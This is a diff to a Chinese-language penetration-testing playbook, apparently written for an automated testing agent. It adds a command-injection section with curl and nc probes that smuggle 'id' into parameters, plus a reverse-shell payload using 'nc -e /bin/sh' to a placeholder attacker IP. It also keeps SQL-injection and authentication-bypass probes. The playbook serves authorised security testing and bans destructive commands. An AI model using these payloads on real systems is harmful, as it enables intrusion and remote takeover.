@@ -46,7 +46,7 @@ curl -s "http://<TARGET_HOST>:<PORT>/api/items?id=1%20AND%20extractvalue(1,conca
 
 ```bash
 # 移除认证凭据直接访问私有资源
-curl -s -i "http://<TARGET_HOST>:<PORT>/api/orders/<ID>" -H "Accept: application/json"
+curl -s -i "http://<TARGET_HOST>:<PORT>/api/<RESOURCE>/<ID>" -H "Accept: application/json"
 ```
 
 ### 验证判据
@@ -162,4 +162,39 @@ echo -n "<ENCODED_HEX>" | xxd -r -p | base64 -d
 - **严禁擅自推断 1KB 极小限制**：单次小范围探测成功（如 0-1023 返回 206）不代表服务端“只允许 1KB 传输”，切勿把个别超时过度概括为“限制 1KB”；
 - **严禁手搓高并发碎包脚本**：严禁编写 Node.js/Python 脚本将数 MB 文件拆分为上万个 1KB 碎片进行并发请求或基准测速；
 - **必须设置明确超时**：所有下载命令必须显式指定 `-m <秒数>`（如 `-m 30` 或 `-m 60`），防止因单次阻塞耗尽任务全局生命周期。
+
+---
+
+## 操作系统命令注入与参数拼接测试 (OS Command Injection / RCE) <a id="command-injection"></a>
+`[ExpeL Confidence: 3 | Hits: 1]`
+
+### 1. 适用场景
+- Web 接口或自定义 TCP 文本协议接口（如管理终端、查看文件/网络诊断端点）接收参数并在后台调用系统 Shell 执行；
+- 后端缺乏严格白名单校验或参数未转义，直接拼接到 `system()`、`exec()` 或 `popen()` 中。
+
+### 2. 标准探测作业流 (SOP)
+1. **多重分隔符与拼接探针**：
+   在参数后尝试经典 Shell 拼接符，测试是否触发第二条命令执行：
+   ```bash
+   # Web 接口探针（分号、管道符、逻辑与/或、子 Shell）
+   curl -s -i "http://<TARGET_HOST>:<PORT>/endpoint?file=test;id;"
+   curl -s -i "http://<TARGET_HOST>:<PORT>/endpoint?file=test|id"
+   curl -s -i "http://<TARGET_HOST>:<PORT>/endpoint?file=test\$(id)"
+
+   # 自定义网络协议 / 原始端口探针 (通过 nc 管道发送单行注入)
+   printf "VIEW test.txt; id;\n" | nc -w 3 <TARGET_HOST> <PORT>
+   printf "DEBUG\nVIEW notes.txt; id;\n" | nc -w 3 <TARGET_HOST> <PORT>
+   ```
+2. **反向 Shell 验证与非交互命令回显**：
+   若无直接回显（盲注），通过带外回连或端口监听验证执行：
+   ```bash
+   # 测试带外连通性
+   printf "VIEW test.txt; nc -e /bin/sh <ATTACKER_IP> <PORT>;\n" | nc -w 3 <TARGET_HOST> <PORT>
+   ```
+
+### 3. 验证判据 (Oracle)
+- 响应报文中明确返回操作系统凭据特征：如 `uid=[0-9]+.*gid=[0-9]+`，或操作系统版本、当前用户名（`whoami`）。
+
+### 4. 作业红线
+- 严禁执行具有破坏性、覆盖性或不可逆的命令（如 `rm`、`mkfs`、系统关机重启等）；探测必须以只读命令（`id`, `whoami`, `uname -a`）为唯一验收标准。
 
